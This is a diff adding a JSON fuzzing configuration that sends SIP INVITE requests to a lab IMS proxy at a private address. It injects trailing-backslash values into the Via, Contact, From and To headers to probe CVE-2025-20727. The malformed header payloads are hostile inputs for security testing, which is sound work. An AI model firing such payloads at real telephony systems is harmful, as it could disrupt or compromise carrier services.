@@ -1,0 +1,43 @@
+{
+  "type": "INVITE",
+  "transport": "UDP",
+  "dst_ip": "172.22.0.21",
+  "dst_port": 5060,
+  "iterations": 12,
+  "delay_ms": 200,
+  "base_params": {
+    "domain": "ims.mnc001.mcc001.3gppnetwork.org",
+    "msisdn": "222222",
+    "from_user": "111111",
+    "pcscf_host": "172.22.0.21",
+    "pcscf_port": 5060,
+    "contact_host": "172.22.0.21",
+    "contact_port": 5060
+  },
+  "fuzz_fields": {
+    "headers": {
+      "X-Probe-Id": "cve2025-20727-headers",
+      "Via": [
+        "SIP/2.0/UDP 172.22.0.21:5060;branch=z9hG4bKtest{hex:5c}",
+        "SIP/2.0/UDP 172.22.0.21:5060;received={hex:5c}",
+        "SIP/2.0/UDP 172.22.0.21:5060;rport={hex:5c}"
+      ],
+      "Contact": [
+        "<sip:111111@172.22.0.21:5060;transport=udp>;expires={hex:5c}",
+        "<sip:111111@172.22.0.21:5060;{hex:5c}>",
+        "<sip:{hex:5c}@172.22.0.21:5060>"
+      ],
+      "From": [
+        "<sip:111111@ims.mnc001.mcc001.3gppnetwork.org>;tag={hex:5c}",
+        "<sip:{hex:5c}@ims.mnc001.mcc001.3gppnetwork.org>;tag=test",
+        "<sip:111111@{hex:5c}>;tag=test"
+      ],
+      "To": [
+        "<sip:222222@ims.mnc001.mcc001.3gppnetwork.org>;tag={hex:5c}",
+        "<sip:{hex:5c}@ims.mnc001.mcc001.3gppnetwork.org>",
+        "<sip:222222@{hex:5c}>"
+      ]
+    }
+  },
+  "_comment": "CVE-2025-20727: Various request headers with trailing backslash"
+}
